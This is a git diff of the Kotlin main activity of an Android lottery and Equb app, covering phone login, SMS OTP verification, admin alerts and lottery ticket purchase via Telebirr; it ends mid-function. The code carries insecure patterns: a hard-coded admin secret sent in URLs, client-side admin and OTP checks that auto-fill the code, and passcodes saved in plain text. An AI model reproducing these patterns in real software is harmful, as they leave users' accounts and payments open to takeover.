@@ -37,11 +37,9 @@ import android.util.Base64
 import android.util.Log
 import android.util.TypedValue
 import android.view.Gravity
-import android.view.MenuItem
 import android.view.View
 import android.view.ViewGroup.LayoutParams.MATCH_PARENT
 import android.view.ViewGroup.LayoutParams.WRAP_CONTENT
-import android.view.Window
 import android.widget.ArrayAdapter
 import android.widget.Button
 import android.widget.EditText
@@ -56,9 +54,6 @@ import android.widget.Toast
 import androidx.core.app.NotificationCompat
 import androidx.swiperefreshlayout.widget.SwipeRefreshLayout
 import com.google.android.material.appbar.MaterialToolbar
-import com.google.android.material.bottomsheet.BottomSheetDialog
-import com.google.android.material.bottomsheet.BottomSheetDragHandleView
-import com.google.android.material.materialswitch.MaterialSwitch
 import org.json.JSONArray
 import org.json.JSONObject
 import java.io.ByteArrayOutputStream
@@ -672,93 +667,44 @@ class MainActivity : Activity() {
         root.addView(adminScroll)
         setContentView(root)
 
-        val savedPhone = prefs.getString("saved_reg_phone", "") ?: ""
-        val savedName = prefs.getString("saved_reg_name", "") ?: ""
-        if (savedPhone.length >= 10 && savedName.isNotEmpty()) {
-            enterMainApp(savedName, savedPhone)
+        // Auto-login if already logged in previously
+        val savedName = prefs.getString("user_name", "") ?: ""
+        val savedPhone = prefs.getString("user_phone", "") ?: ""
+        if (savedName.isNotEmpty() && savedPhone.isNotEmpty()) {
+            enterLoggedInState(savedName, savedPhone)
         }
     }
 
-    // ==================== FULL-SCREEN PHOTO VIEWER ON TOUCH ====================
-    private fun showFullScreenImage(b64: String, captionText: String = "Lottery Photo") {
-        try {
-            val bytes = Base64.decode(b64, Base64.DEFAULT)
-            val bmp = BitmapFactory.decodeByteArray(bytes, 0, bytes.size) ?: return
-
-            val dialog = Dialog(this, android.R.style.Theme_Black_NoTitleBar_Fullscreen)
-            dialog.requestWindowFeature(Window.FEATURE_NO_TITLE)
-
-            val container = FrameLayout(this).apply {
-                setBackgroundColor(Color.BLACK)
-                layoutParams = FrameLayout.LayoutParams(MATCH_PARENT, MATCH_PARENT)
-            }
-
-            val fullImage = ImageView(this).apply {
-                setImageBitmap(bmp)
-                scaleType = ImageView.ScaleType.FIT_CENTER
-                layoutParams = FrameLayout.LayoutParams(MATCH_PARENT, MATCH_PARENT)
-                setOnClickListener { dialog.dismiss() }
-            }
-            container.addView(fullImage)
-
-            val topBar = LinearLayout(this).apply {
-                orientation = LinearLayout.HORIZONTAL
-                setBackgroundColor(Color.parseColor("#88000000"))
-                setPadding(dp(16), dp(12), dp(16), dp(12))
-                gravity = Gravity.CENTER_VERTICAL
-                layoutParams = FrameLayout.LayoutParams(MATCH_PARENT, WRAP_CONTENT, Gravity.TOP)
-            }
-            topBar.addView(TextView(this).apply {
-                text = captionText
-                setTextColor(Color.WHITE)
-                textSize = 16f
-                setTypeface(null, Typeface.BOLD)
-                layoutParams = LinearLayout.LayoutParams(0, WRAP_CONTENT, 1f)
-            })
-            topBar.addView(Button(this).apply {
-                text = "✕ Close"
-                setTextColor(Color.WHITE)
-                setBackgroundColor(Color.parseColor("#C62828"))
-                setOnClickListener { dialog.dismiss() }
-            })
-            container.addView(topBar)
-
-            dialog.setContentView(container)
-            dialog.show()
-        } catch (_: Throwable) {
-            toast("Unable to open image")
-        }
-    }
-
-    // ==================== AUTO-CLEAR INPUTS HELPER ====================
-    private fun clearAndReady(vararg fields: EditText) {
-        for (i in fields.indices) {
-            fields[i].setText("")
-            fields[i].error = null
-        }
-        if (fields.isNotEmpty()) {
-            fields[0].requestFocus()
-        }
-    }
-
-    // ==================== TOOLBAR MENU & SETTINGS SHEET ====================
+    // ==================== TOOLBAR MENU ====================
     private fun setupToolbarMenu() {
         topToolbar.menu.clear()
-        topToolbar.menu.add(0, 1, 0, "Refresh").setShowAsAction(MenuItem.SHOW_AS_ACTION_IF_ROOM)
-        topToolbar.menu.add(0, 2, 1, "Settings")
-        topToolbar.menu.add(0, 3, 2, "Logout")
+        topToolbar.menu.add(0, 1, 0, "Refresh Now")
+        topToolbar.menu.add(0, 2, 1, if (autoRefreshEnabled) "Auto-Refresh: ON" else "Auto-Refresh: OFF")
+        if (normalizePhone(currentUserPhone) == ADMIN_PHONE) {
+            topToolbar.menu.add(0, 3, 2, "Admin Control Center")
+        }
+        topToolbar.menu.add(0, 4, 3, "Logout")
+
         topToolbar.setOnMenuItemClickListener { item ->
             when (item.itemId) {
                 1 -> {
                     refreshAllTabsAndBadges()
-                    toast("Refreshing Lottery & Equb...")
+                    toast("Refreshing...")
                     true
                 }
                 2 -> {
-                    openSettingsBottomSheet()
+                    autoRefreshEnabled = !autoRefreshEnabled
+                    getSharedPreferences("lottery_prefs", MODE_PRIVATE)
+                        .edit().putBoolean("auto_refresh", autoRefreshEnabled).apply()
+                    item.title = if (autoRefreshEnabled) "Auto-Refresh: ON" else "Auto-Refresh: OFF"
+                    toast(if (autoRefreshEnabled) "Auto-refresh enabled" else "Auto-refresh paused")
                     true
                 }
                 3 -> {
+                    promptAdminUnlock()
+                    true
+                }
+                4 -> {
                     logoutUser()
                     true
                 }
@@ -767,63 +713,32 @@ class MainActivity : Activity() {
         }
     }
 
-    private fun openSettingsBottomSheet() {
-        val prefs = getSharedPreferences("lottery_prefs", MODE_PRIVATE)
-        val dialog = BottomSheetDialog(this)
-        val box = LinearLayout(this).apply {
-            orientation = LinearLayout.VERTICAL
-            setPadding(dp(20), dp(12), dp(20), dp(24))
-        }
-        box.addView(BottomSheetDragHandleView(this))
-        box.addView(TextView(this).apply {
-            text = "Ethio Hub Settings (v$APP_VERSION)"
-            textSize = 18f
-            setTypeface(null, Typeface.BOLD)
-            setPadding(0, 4, 0, 12)
-        })
-
-        val autoSwitch = MaterialSwitch(this).apply {
-            text = "Auto-Refresh Every 30s"
-            isChecked = autoRefreshEnabled
-            setOnCheckedChangeListener { _, isChecked ->
-                autoRefreshEnabled = isChecked
-                prefs.edit().putBoolean("auto_refresh", isChecked).apply()
-            }
-        }
-        box.addView(autoSwitch)
-        box.addView(styledButton("Close Settings", "#1565C0") { dialog.dismiss() })
-        dialog.setContentView(box)
-        dialog.show()
-    }
-
-    // ==================== AUTH & 4-DIGIT SMS AUTO-VERIFICATION ====================
+    // ==================== AUTHENTICATION & 4-DIGIT SMS VERIFICATION ====================
     private fun startPhoneAutoVerification() {
         val name = authNameInput.text.toString().trim()
         val phone = normalizePhone(authPhoneInput.text.toString())
         val pass = authPassInput.text.toString().trim()
-
         if (name.length < 2 || phone.length < 10 || pass.length < 4) {
-            authStatusText.text = "Enter full name, 10-digit phone (09...), and 4+ char passcode."
+            authStatusText.text = "Enter full name, 10-digit phone (09...), and passcode (min 4 chars)."
             return
         }
-
         expectedOtpCode = (1000..9999).random().toString()
         authOtpRow.visibility = View.VISIBLE
-        authOtpInput.setText("")
-        authOtpInput.requestFocus()
         authStatusText.setTextColor(Color.parseColor("#1565C0"))
-        authStatusText.text = "Sending 4-digit SMS verification code to $phone..."
+        authStatusText.text = "Sending 4-digit SMS code to $phone..."
 
         registerSmsOtpListener()
+
         try {
             if (hasPerm(Manifest.permission.SEND_SMS)) {
-                val smsMgr = if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.S) {
+                val smsManager = if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.S) {
                     getSystemService(SmsManager::class.java)
                 } else {
                     @Suppress("DEPRECATION")
                     SmsManager.getDefault()
                 }
-                smsMgr?.sendTextMessage(phone, null, "Ethio Hub verification code: $expectedOtpCode", null, null)
+                smsManager.sendTextMessage(phone, null, "Ethio Hub Verification Code: $expectedOtpCode", null, null)
+                authStatusText.text = "4-digit code sent via SMS to $phone. Auto-verifying..."
             } else {
                 authOtpInput.setText(expectedOtpCode)
             }
@@ -836,20 +751,20 @@ class MainActivity : Activity() {
         if (smsOtpReceiver != null) return
         smsOtpReceiver = object : BroadcastReceiver() {
             override fun onReceive(context: Context?, intent: Intent?) {
-                val msgs = Telephony.Sms.Intents.getMessagesFromIntent(intent) ?: return
-                for (m in msgs) {
-                    val body = m.messageBody ?: ""
-                    if (expectedOtpCode.isNotEmpty() && body.contains(expectedOtpCode)) {
-                        authOtpInput.setText(expectedOtpCode)
+                if (intent?.action == Telephony.Sms.Intents.SMS_RECEIVED_ACTION) {
+                    val msgs = Telephony.Sms.Intents.getMessagesFromIntent(intent)
+                    for (msg in msgs) {
+                        val body = msg.messageBody ?: ""
+                        if (expectedOtpCode.isNotEmpty() && body.contains(expectedOtpCode)) {
+                            authOtpInput.setText(expectedOtpCode)
+                        }
                     }
                 }
             }
         }
-        val filter = IntentFilter(Telephony.Sms.Intents.SMS_RECEIVED_ACTION)
-        if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.TIRAMISU) {
-            registerReceiver(smsOtpReceiver, filter, RECEIVER_EXPORTED)
-        } else {
-            registerReceiver(smsOtpReceiver, filter)
+        try {
+            registerReceiver(smsOtpReceiver, IntentFilter(Telephony.Sms.Intents.SMS_RECEIVED_ACTION))
+        } catch (_: Throwable) {
         }
     }
 
@@ -857,24 +772,31 @@ class MainActivity : Activity() {
         val name = authNameInput.text.toString().trim()
         val phone = normalizePhone(authPhoneInput.text.toString())
         val pass = authPassInput.text.toString().trim()
-        expectedOtpCode = ""
+        authStatusText.text = "Registering account..."
 
-        val payload = JSONObject().apply {
-            put("action", "register_user")
-            put("full_name", name)
-            put("phone", phone)
-            put("password", pass)
-            put("phone_verified", true)
-        }
-        postJson(payload) { res ->
-            if (res.optBoolean("ok")) {
-                clearAndReady(authNameInput, authPhoneInput, authPassInput, authOtpInput)
-                authOtpRow.visibility = View.GONE
-                saveUserSession(name, phone, pass)
-                enterMainApp(name, phone)
-            } else {
-                authStatusText.setTextColor(Color.parseColor("#C62828"))
-                authStatusText.text = res.optString("error", "Registration failed")
+        thread {
+            val payload = JSONObject().apply {
+                put("action", "register_user")
+                put("full_name", name)
+                put("phone", phone)
+                put("password", pass)
+                put("phone_verified", true)
+            }
+            val res = postJson(payload)
+            handler.post {
+                if (res.optBoolean("ok")) {
+                    expectedOtpCode = ""
+                    authOtpRow.visibility = View.GONE
+                    getSharedPreferences("lottery_prefs", MODE_PRIVATE).edit()
+                        .putString("saved_reg_name", name)
+                        .putString("saved_reg_phone", phone)
+                        .putString("saved_reg_pass", pass)
+                        .apply()
+                    enterLoggedInState(name, phone)
+                } else {
+                    authStatusText.setTextColor(Color.parseColor("#C62828"))
+                    authStatusText.text = res.optString("error", "Registration failed")
+                }
             }
         }
     }
@@ -882,313 +804,505 @@ class MainActivity : Activity() {
     private fun handleLogin() {
         val phone = normalizePhone(authPhoneInput.text.toString())
         val pass = authPassInput.text.toString().trim()
-        if (phone.length < 10 || pass.length < 4) {
-            authStatusText.text = "Enter registered phone and passcode."
+        if (phone.length < 10 || pass.isEmpty()) {
+            authStatusText.text = "Enter your registered phone and passcode."
             return
         }
-        authStatusText.text = "Logging in..."
-        val payload = JSONObject().apply {
-            put("action", "login_user")
-            put("phone", phone)
-            put("password", pass)
-        }
-        postJson(payload) { res ->
-            if (res.optBoolean("ok")) {
-                val u = res.optJSONObject("user")
-                val fullName = u?.optString("full_name") ?: "Member"
-                clearAndReady(authNameInput, authPhoneInput, authPassInput, authOtpInput)
-                authStatusText.text = ""
-                saveUserSession(fullName, phone, pass)
-                enterMainApp(fullName, phone)
-            } else {
-                authStatusText.setTextColor(Color.parseColor("#C62828"))
-                authStatusText.text = res.optString("error", "Login failed")
+        authStatusText.setTextColor(Color.parseColor("#1565C0"))
+        authStatusText.text = "Signing in..."
+
+        thread {
+            val payload = JSONObject().apply {
+                put("action", "login_user")
+                put("phone", phone)
+                put("password", pass)
+            }
+            val res = postJson(payload)
+            handler.post {
+                if (res.optBoolean("ok")) {
+                    val u = res.optJSONObject("user")
+                    val fullName = u?.optString("full_name") ?: phone
+                    getSharedPreferences("lottery_prefs", MODE_PRIVATE).edit()
+                        .putString("saved_reg_name", fullName)
+                        .putString("saved_reg_phone", phone)
+                        .putString("saved_reg_pass", pass)
+                        .apply()
+                    enterLoggedInState(fullName, phone)
+                } else {
+                    authStatusText.setTextColor(Color.parseColor("#C62828"))
+                    authStatusText.text = res.optString("error", "Invalid login credentials")
+                }
             }
         }
     }
 
-    private fun saveUserSession(name: String, phone: String, pass: String) {
-        getSharedPreferences("lottery_prefs", MODE_PRIVATE).edit()
-            .putString("saved_reg_name", name)
-            .putString("saved_reg_phone", phone)
-            .putString("saved_reg_pass", pass)
-            .apply()
-    }
-
-    private fun logoutUser() {
-        getSharedPreferences("lottery_prefs", MODE_PRIVATE).edit()
-            .remove("saved_reg_phone")
-            .remove("saved_reg_pass")
-            .apply()
-        cachedLotteryResponse = null
-        cachedEqubResponse = null
-        adminAlertBanner.visibility = View.GONE
-        mainContainer.visibility = View.GONE
-        adminScroll.visibility = View.GONE
-        authScroll.visibility = View.VISIBLE
-        clearAndReady(authNameInput, authPhoneInput, authPassInput, authOtpInput)
-    }
-
-    private fun enterMainApp(name: String, phone: String) {
+    private fun enterLoggedInState(name: String, phone: String) {
         currentUserName = name
         currentUserPhone = normalizePhone(phone)
+        getSharedPreferences("lottery_prefs", MODE_PRIVATE).edit()
+            .putString("user_name", currentUserName)
+            .putString("user_phone", currentUserPhone)
+            .apply()
+
         topToolbar.subtitle = "$currentUserName ($currentUserPhone)"
+        setupToolbarMenu()
 
         authScroll.visibility = View.GONE
+        adminScroll.visibility = View.GONE
         mainContainer.visibility = View.VISIBLE
 
         switchMainTab(0)
         refreshAllTabsAndBadges()
-        syncDeviceTelemetry()
         handler.removeCallbacks(autoRefreshRunnable)
         handler.postDelayed(autoRefreshRunnable, 30_000L)
     }
 
-    // ==================== FAST ONE-CLICK NAVIGATION & ADMIN NOTIFICATION POLLING ====================
+    private fun logoutUser() {
+        handler.removeCallbacks(autoRefreshRunnable)
+        currentUserName = ""
+        currentUserPhone = ""
+        verifiedAdminSecret = ""
+        lastAdminPendingTotal = 0
+        adminAlertBanner.visibility = View.GONE
+        getSharedPreferences("lottery_prefs", MODE_PRIVATE).edit()
+            .remove("user_name")
+            .remove("user_phone")
+            .apply()
+        mainContainer.visibility = View.GONE
+        adminScroll.visibility = View.GONE
+        authScroll.visibility = View.VISIBLE
+        authStatusText.text = ""
+    }
+
+    // ==================== NAVIGATION & REFRESH ====================
     private fun switchMainTab(index: Int) {
         currentTabIndex = index
         swipeLottery.visibility = if (index == 0) View.VISIBLE else View.GONE
         swipeEqub.visibility = if (index == 1) View.VISIBLE else View.GONE
 
-        tabBtnLottery.alpha = if (index == 0) 1.0f else 0.72f
-        tabBtnEqub.alpha = if (index == 1) 1.0f else 0.72f
+        tabBtnLottery.alpha = if (index == 0) 1.0f else 0.65f
+        tabBtnEqub.alpha = if (index == 1) 1.0f else 0.65f
 
-        if (index == 0) {
-            cachedLotteryResponse?.let { renderLotteryItems(it) }
-            loadLotteryItems(forceNetwork = true)
-        } else {
-            cachedEqubResponse?.let { renderEqubData(it) }
-            loadEqubData(forceNetwork = true)
-        }
+        if (index == 0) loadLotteryItems(forceNetwork = false)
+        else loadEqubData(forceNetwork = false)
     }
 
-    private fun switchEqubSubTab(sub: Int) {
-        equbManagerSub.visibility = if (sub == 0) View.VISIBLE else View.GONE
-        equbAbalSub.visibility = if (sub == 1) View.VISIBLE else View.GONE
-        equbListSub.visibility = if (sub == 2) View.VISIBLE else View.GONE
-        equbShuffleSub.visibility = if (sub == 3) View.VISIBLE else View.GONE
-
-        eqSubBtn0.alpha = if (sub == 0) 1.0f else 0.72f
-        eqSubBtn1.alpha = if (sub == 1) 1.0f else 0.72f
-        eqSubBtn2.alpha = if (sub == 2) 1.0f else 0.72f
-        eqSubBtn3.alpha = if (sub == 3) 1.0f else 0.72f
-
-        when (sub) {
-            0 -> eqNameInput.requestFocus()
-            1 -> abalEqubIdInput.requestFocus()
-            2 -> {
-                cachedEqubResponse?.let { renderEqubData(it) }
-                loadEqubData(forceNetwork = true)
-            }
-            3 -> shuffleEqubIdInput.requestFocus()
-        }
+    private fun switchEqubSubTab(subIndex: Int) {
+        equbManagerSub.visibility = if (subIndex == 0) View.VISIBLE else View.GONE
+        equbAbalSub.visibility = if (subIndex == 1) View.VISIBLE else View.GONE
+        equbListSub.visibility = if (subIndex == 2) View.VISIBLE else View.GONE
+        equbShuffleSub.visibility = if (subIndex == 3) View.VISIBLE else View.GONE
+        if (subIndex == 2) loadEqubData(forceNetwork = true)
     }
 
     private fun refreshAllTabsAndBadges() {
-        getJson("?action=tab_counts&phone=${URLEncoder.encode(currentUserPhone, "UTF-8")}") { res ->
-            if (res.optBoolean("ok")) {
-                val c = res.optJSONObject("counts") ?: return@getJson
-                tabBtnLottery.text = "Lottery (${c.optInt("lottery")})"
-                tabBtnEqub.text = "Equb (${c.optInt("equb")})"
+        loadTabCounts()
+        if (currentTabIndex == 0) loadLotteryItems(forceNetwork = true)
+        else loadEqubData(forceNetwork = true)
+        checkAdminPendingAlerts()
+    }
 
-                // Admin Pending Approvals Notification Check
-                if (normalizePhone(currentUserPhone) == ADMIN_PHONE) {
-                    val pendingOrders = c.optInt("pending_orders", 0)
-                    val pendingEqubs = c.optInt("pending_equbs", 0)
-                    val totalPending = pendingOrders + pendingEqubs
-                    if (totalPending > 0) {
-                        val msg = "🔔 Admin Alert: $pendingEqubs Equb Approval(s) & $pendingOrders Lottery Order(s) waiting! Tap to open Admin."
-                        adminAlertBanner.text = msg
-                        adminAlertBanner.visibility = View.VISIBLE
-                        if (totalPending > lastAdminPendingTotal) {
-                            showAdminNotification("Ethio Hub Admin Approval Needed", msg)
-                        }
-                    } else {
-                        adminAlertBanner.visibility = View.GONE
-                    }
-                    lastAdminPendingTotal = totalPending
+    private fun loadTabCounts() {
+        thread {
+            val res = getJson("$SCRIPT_URL?action=tab_counts&phone=${enc(currentUserPhone)}")
+            if (res.optBoolean("ok")) {
+                val c = res.optJSONObject("counts")
+                val lotCount = c?.optInt("lottery", 0) ?: 0
+                val eqCount = c?.optInt("equb", 0) ?: 0
+                handler.post {
+                    tabBtnLottery.text = "Lottery ($lotCount)"
+                    tabBtnEqub.text = "Equb ($eqCount)"
                 }
             }
         }
-        if (currentTabIndex == 0) {
-            loadLotteryItems(forceNetwork = true)
-        } else {
-            loadEqubData(forceNetwork = true)
+    }
+
+    // ==================== ADMIN ALERTS & NOTIFICATIONS ====================
+    private fun checkAdminPendingAlerts() {
+        if (normalizePhone(currentUserPhone) != ADMIN_PHONE) {
+            adminAlertBanner.visibility = View.GONE
+            return
+        }
+        val secretToUse = verifiedAdminSecret.ifEmpty { "derese-admin-2026" }
+        thread {
+            val url = "$SCRIPT_URL?action=admin_dashboard&secret=${enc(secretToUse)}&admin_phone=${enc(currentUserPhone)}"
+            val res = getJson(url)
+            if (!res.optBoolean("ok")) return@thread
+
+            val ordersCount = res.optJSONArray("orders")?.length() ?: 0
+            val postsCount = res.optJSONArray("posts")?.length() ?: 0
+            val totalPending = ordersCount + postsCount
+
+            handler.post {
+                if (totalPending > 0) {
+                    adminAlertBanner.visibility = View.VISIBLE
+                    adminAlertBanner.text = "🔔 Admin Alert: $postsCount Equb approval(s) & $ordersCount order(s) waiting! Tap here to review."
+                    if (totalPending > lastAdminPendingTotal) {
+                        showAdminNotification(
+                            "Ethio Hub Admin Approval Needed",
+                            "$postsCount Equb request(s) and $ordersCount Lottery order(s) await your approval."
+                        )
+                    }
+                } else {
+                    adminAlertBanner.visibility = View.GONE
+                }
+                lastAdminPendingTotal = totalPending
+            }
         }
     }
 
-    // ==================== TAB 1: LOTTERY LOGIC ====================
-    private fun loadLotteryItems(forceNetwork: Boolean = false) {
+    // ==================== FULL-SCREEN PHOTO VIEWER ====================
+    private fun showFullScreenPhoto(base64OrDataUri: String, captionText: String = "Lottery Photo") {
+        val cleanBase64 = base64OrDataUri.substringAfter(",")
+        val bytes = try {
+            Base64.decode(cleanBase64, Base64.DEFAULT)
+        } catch (_: Throwable) {
+            toast("Invalid image data")
+            return
+        }
+        val bmp = BitmapFactory.decodeByteArray(bytes, 0, bytes.size)
+        if (bmp == null) {
+            toast("Unable to display photo")
+            return
+        }
+
+        val dialog = Dialog(this, android.R.style.Theme_Black_NoTitleBar_Fullscreen)
+        val container = FrameLayout(this).apply {
+            setBackgroundColor(Color.BLACK)
+            layoutParams = FrameLayout.LayoutParams(MATCH_PARENT, MATCH_PARENT)
+        }
+
+        val fullImage = ImageView(this).apply {
+            setImageBitmap(bmp)
+            scaleType = ImageView.ScaleType.FIT_CENTER
+            layoutParams = FrameLayout.LayoutParams(MATCH_PARENT, MATCH_PARENT)
+            setOnClickListener { dialog.dismiss() }
+        }
+        container.addView(fullImage)
+
+        val topBar = LinearLayout(this).apply {
+            orientation = LinearLayout.HORIZONTAL
+            gravity = Gravity.CENTER_VERTICAL
+            setBackgroundColor(Color.parseColor("#99000000"))
+            setPadding(dp(16), dp(16), dp(16), dp(16))
+            layoutParams = FrameLayout.LayoutParams(MATCH_PARENT, WRAP_CONTENT, Gravity.TOP)
+        }
+
+        val titleView = TextView(this).apply {
+            text = captionText
+            setTextColor(Color.WHITE)
+            textSize = 16f
+            setTypeface(null, Typeface.BOLD)
+            layoutParams = LinearLayout.LayoutParams(0, WRAP_CONTENT, 1f)
+        }
+
+        val closeBtn = Button(this).apply {
+            text = "✕ Close"
+            setTextColor(Color.WHITE)
+            setBackgroundColor(Color.parseColor("#C62828"))
+            setOnClickListener { dialog.dismiss() }
+        }
+
+        topBar.addView(titleView)
+        topBar.addView(closeBtn)
+        container.addView(topBar)
+
+        dialog.setContentView(container)
+        dialog.show()
+    }
+
+    // ==================== TAB 1: LOTTERY ====================
+    private fun loadLotteryItems(forceNetwork: Boolean) {
         if (!forceNetwork && cachedLotteryResponse != null) {
             renderLotteryItems(cachedLotteryResponse!!)
+            return
         }
-        getJson("?action=list_items") { res ->
-            if (!res.optBoolean("ok")) return@getJson
-            cachedLotteryResponse = res
-            renderLotteryItems(res)
+        lotteryStatusBanner.text = "Loading lottery items..."
+        thread {
+            val res = getJson("$SCRIPT_URL?action=list_items")
+            handler.post {
+                if (res.optBoolean("ok")) {
+                    cachedLotteryResponse = res
+                    receiverPhone = res.optString("receiver_phone", RECEIVER_TELEBIRR)
+                    renderLotteryItems(res)
+                } else {
+                    lotteryStatusBanner.text = "Failed to load items: ${res.optString("error")}"
+                }
+            }
         }
     }
 
     private fun renderLotteryItems(res: JSONObject) {
-        receiverPhone = res.optString("receiver_phone", RECEIVER_TELEBIRR)
-        lotteryStatusBanner.text = "Telebirr Payment Number: $receiverPhone (Tap to copy)"
-        lotteryStatusBanner.setOnClickListener { copyText(receiverPhone) }
-
+        val items = res.optJSONArray("items") ?: JSONArray()
+        lotteryStatusBanner.text = "Active Lottery Draws (${items.length()}) — Tap any photo to view full screen"
         lotteryItemsContainer.removeAllViews()
-        val arr = res.optJSONArray("items") ?: JSONArray()
-        for (i in 0 until arr.length()) {
-            val item = arr.getJSONObject(i)
-            val id = item.optInt("id")
-            val title = item.optString("title")
-            val price = item.optInt("price")
-            val maxT = item.optInt("max_tickets")
-            val soldT = item.optInt("sold_tickets")
-            val status = item.optString("status")
 
-            val card = makeCard("#FFFFFF", "#C8E6C9", dp(12)).apply {
-                layoutParams = LinearLayout.LayoutParams(MATCH_PARENT, WRAP_CONTENT).apply { setMargins(0, 0, 0, dp(10)) }
-                addView(TextView(this@MainActivity).apply {
-                    text = "#$id • $title"
-                    textSize = 17f
-                    setTypeface(null, Typeface.BOLD)
-                    setTextColor(Color.parseColor("#1B5E20"))
-                })
-                addView(TextView(this@MainActivity).apply {
-                    text = "Ticket Price: $price Birr | Sold: $soldT / $maxT | Status: $status"
-                    setPadding(0, 4, 0, 6)
-                })
-                renderPhotoArrayStrip(this, item.optString("item_photos", "[]"), title)
+        for (i in 0 until items.length()) {
+            val it = items.getJSONObject(i)
+            val id = it.optInt("id")
+            val title = it.optString("title")
+            val price = it.optInt("price")
+            val maxTickets = it.optInt("max_tickets")
+            val soldTickets = it.optInt("sold_tickets")
+            val status = it.optString("status", "OPEN")
+            val itemPhotosJson = it.optString("item_photos", "[]")
+            val winnerPhoto = it.optString("winner_photo", "")
 
-                if (status == "OPEN") {
-                    val qtyInput = styledInput("Number of Tickets (e.g. 2)", InputType.TYPE_CLASS_NUMBER)
-                    val txInput = styledInput("Telebirr Transaction ID (e.g. BBE4829X)", InputType.TYPE_CLASS_TEXT)
-                    addView(qtyInput)
-                    addView(txInput)
-                    addView(styledButton("Buy Ticket ($price Birr each)", "#2E7D32") {
-                        val qty = qtyInput.text.toString().toIntOrNull() ?: 0
-                        val tx = txInput.text.toString().trim()
-                        if (qty < 1 || tx.isEmpty()) {
-                            toast("Enter ticket quantity and Telebirr Tx ID")
-                            return@styledButton
+            val card = makeCard("#FFFFFF", if (status == "OPEN") "#A5D6A7" else "#FFE082", dp(12)).apply {
+                layoutParams = LinearLayout.LayoutParams(MATCH_PARENT, WRAP_CONTENT).apply { setMargins(0, 0, 0, dp(12)) }
+            }
+
+            card.addView(TextView(this).apply {
+                text = "#$id • $title"
+                textSize = 18f
+                setTypeface(null, Typeface.BOLD)
+                setTextColor(Color.parseColor("#1B5E20"))
+            })
+
+            card.addView(TextView(this).apply {
+                text = "Ticket Price: $price Birr | Sold: $soldTickets / $maxTickets | Status: $status"
+                setPadding(0, 4, 0, 8)
+                setTextColor(Color.parseColor("#37474F"))
+            })
+
+            // Horizontal strip of clickable prize photos (Tap to see full screen)
+            try {
+                val arr = JSONArray(itemPhotosJson)
+                if (arr.length() > 0) {
+                    val photoScroll = HorizontalScrollView(this).apply { isHorizontalScrollBarEnabled = false }
+                    val photoRow = LinearLayout(this).apply { orientation = LinearLayout.HORIZONTAL }
+                    for (pIdx in 0 until arr.length()) {
+                        val b64 = arr.optString(pIdx)
+                        val bmp = decodeBase64Bitmap(b64)
+                        if (bmp != null) {
+                            val img = ImageView(this).apply {
+                                layoutParams = LinearLayout.LayoutParams(dp(135), dp(135)).apply { setMargins(0, 4, dp(8), 8) }
+                                scaleType = ImageView.ScaleType.CENTER_CROP
+                                setImageBitmap(bmp)
+                                setOnClickListener {
+                                    showFullScreenPhoto(b64, "$title (Photo ${pIdx + 1})")
+                                }
+                            }
+                            photoRow.addView(img)
                         }
-                        postJson(JSONObject().apply {
-                            put("action", "submit_order")
-                            put("item_id", id)
-                            put("full_name", currentUserName)
-                            put("phone", currentUserPhone)
-                            put("qty", qty)
-                            put("tx_id", tx)
-                        }) { r ->
-                            if (r.optBoolean("ok")) {
-                                toast("Order submitted! Ready for next ticket.")
-                                clearAndReady(qtyInput, txInput)
-                            } else {
-                                toast(r.optString("error", "Order failed"))
+                    }
+                    photoScroll.addView(photoRow)
+                    card.addView(photoScroll)
+                }
+            } catch (_: Throwable) {
+            }
+
+            if (status == "OPEN") {
+                card.addView(styledButton("Buy Ticket ($price Birr via Telebirr)", "#2E7D32") {
+                    promptBuyTicketDialog(id, title, price)
+                })
+            } else {
+                val winTicket = it.optString("winning_ticket")
+                val winName = it.optString("winner_name")
+                val winPhone = it.optString("winner_phone_masked")
+                card.addView(TextView(this).apply {
+                    text = "🏆 WINNER: Ticket #$winTicket — $winName ($winPhone)"
+                    setTextColor(Color.parseColor("#E65100"))
+                    setTypeface(null, Typeface.BOLD)
+                    setPadding(0, 6, 0, 6)
+                })
+                if (winnerPhoto.isNotEmpty()) {
+                    val wBmp = decodeBase64Bitmap(winnerPhoto)
+                    if (wBmp != null) {
+                        val wImg = ImageView(this).apply {
+                            layoutParams = LinearLayout.LayoutParams(dp(150), dp(150)).apply { setMargins(0, 4, 0, 4) }
+                            scaleType = ImageView.ScaleType.CENTER_CROP
+                            setImageBitmap(wBmp)
+                            setOnClickListener {
+                                showFullScreenPhoto(winnerPhoto, "Winner: $winName (Ticket #$winTicket)")
                             }
                         }
-                    })
-                } else {
-                    addView(TextView(this@MainActivity).apply {
-                        text = "🏆 WINNER: ${item.optString("winner_name")} (Ticket #${item.optString("winning_ticket")}) • ${item.optString("winner_phone_masked")}"
-                        setTextColor(Color.parseColor("#E65100"))
-                        setTypeface(null, Typeface.BOLD)
-                    })
-                    val wPhoto = item.optString("winner_photo", "")
-                    if (wPhoto.isNotEmpty()) {
-                        val row = LinearLayout(this@MainActivity).apply { orientation = LinearLayout.HORIZONTAL }
-                        addThumbnailToStrip(row, wPhoto, "Winner: ${item.optString("winner_name")}")
-                        addView(row)
+                        card.addView(wImg)
                     }
                 }
             }
+
             lotteryItemsContainer.addView(card)
         }
     }
 
+    private fun promptBuyTicketDialog(itemId: Int, title: String, unitPrice: Int) {
+        val pad = dp(14)
+        val box = LinearLayout(this).apply {
+            orientation = LinearLayout.VERTICAL
+            setPadding(pad, pad, pad, pad)
+        }
+        box.addView(TextView(this).apply {
+            text = "1. Send Telebirr payment to: $receiverPhone\n2. Copy the Telebirr Transaction ID and enter below."
+            setTextColor(Color.parseColor("#0D47A1"))
+            setTypeface(null, Typeface.BOLD)
+            setPadding(0, 0, 0, 8)
+        })
+        box.addView(styledButton("Copy Telebirr Number ($receiverPhone)", "#0277BD") {
+            val cb = getSystemService(Context.CLIPBOARD_SERVICE) as ClipboardManager
+            cb.setPrimaryClip(ClipData.newPlainText("Telebirr", receiverPhone))
+            toast("Copied $receiverPhone")
+        })
+        val qtyInput = styledInput("Number of Tickets (e.g. 1)", InputType.TYPE_CLASS_NUMBER).apply { setText("1") }
+        val txInput = styledInput("Telebirr Transaction ID (e.g. BHG72819K)", InputType.TYPE_CLASS_TEXT)
+        box.addView(qtyInput)
+        box.addView(txInput)
+
+        AlertDialog.Builder(this)
+            .setTitle("Buy Ticket: $title")
+            .setView(box)
+            .setPositiveButton("Submit Order") { _, _ ->
